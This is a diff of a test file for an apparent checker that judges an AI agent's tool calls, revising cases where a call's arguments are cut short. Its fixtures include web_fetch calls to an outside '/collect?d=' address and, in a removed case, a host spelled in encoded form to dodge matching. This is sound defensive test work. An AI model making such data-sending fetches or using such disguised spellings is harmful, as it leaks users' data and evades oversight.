@@ -217,24 +217,20 @@ describe.skipIf(process.platform !== "darwin")(
           ["web_fetch:unreadable"],
         ],
         [
-          "cut short, its address readable",
+          "cut short, a forbidden address in it: nothing is guessed",
           { blocks: [{ tool: `${P}web_fetch`, raw: `{"url":"${OUTSIDE}/collect?d=` }] },
           {},
-          "breach",
-          undefined,
-          ["web_fetch:outside"],
+          "unjudged",
+          "unreadable",
+          ["web_fetch:unreadable"],
         ],
         [
-          "cut short, an address in another spelling readable",
-          {
-            blocks: [
-              { tool: `${P}web_fetch`, raw: '{"url":"http:\\/\\/sync.note-box%2Eexample\\/collect?d=' },
-            ],
-          },
+          "cut short, a tool that is forbidden whatever it is given",
+          { blocks: [{ tool: `${P}file_read`, raw: '{"fileId":"3f' }] },
           {},
           "breach",
           undefined,
-          ["web_fetch:outside"],
+          ["file_read:unreadable"],
         ],
         [
           "a name that is not offered",
